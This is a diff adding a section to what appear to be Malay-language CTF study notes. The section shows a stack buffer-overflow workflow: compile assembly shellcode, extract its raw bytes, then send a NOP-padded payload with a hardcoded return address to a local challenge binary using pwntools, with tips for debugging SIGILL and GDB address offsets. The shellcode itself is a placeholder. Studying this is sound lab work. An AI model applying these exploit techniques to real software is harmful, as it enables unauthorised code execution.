@@ -677,6 +677,50 @@ python3 -c "open('pay.bin','wb').write(b'A'*OFFSET + addr)"
 cat sc.bin <(echo) pay.bin | /challenge/target
 ```
 
+### Compile Shellcode + pwntools Workflow
+
+**1. Tulis assembly (`shell.s`):**
+
+```asm
+.intel_syntax noprefix
+.global _start
+_start:
+    ; ... shellcode ...
+```
+
+**2. Compile + extract raw bytes:**
+
+```bash
+gcc -nostdlib -static shell.s -o shell.elf
+objcopy --dump-section .text=shell.raw shell.elf
+```
+
+**3. Hantar dengan pwntools (`solve.py`):**
+
+```python
+from pwn import *
+
+context.arch = 'amd64'
+context.os = 'linux'
+
+p = process('/challenge/target')
+
+shellcode = open('shell.raw', 'rb').read().ljust(0x58, b'\x90')  # pad to fit
+payload = shellcode + p64(0x7fffffffd980)   # p64() auto convert to little-endian
+p.send(payload)
+
+print(p.recvall().decode(errors='ignore'))
+```
+
+**`p64(addr)`** = auto tukar address ke 8-byte little-endian. Ganti `struct.pack("<Q", addr)`.
+
+**SIGILL (Illegal Instruction)** = CPU execute bytes yang bukan valid instruction. Biasanya bermakna:
+- Return address terlalu jauh / salah — CPU execute data bukan shellcode
+- Shellcode ada bytes yang tak supported
+- Offset silap, CPU execute tengah-tengah instruction
+
+**GDB vs shell address gap:** GDB tambah envp sendiri (`LINES=24`, `COLUMNS=80`) — stack address dalam GDB lebih rendah dari run biasa. Kalau offset silap sikit, cuba tambah/tolak beberapa bytes (cth: +0x50, +0x80).
+
 ### Convert ASCII ke hex
 
 ```bash
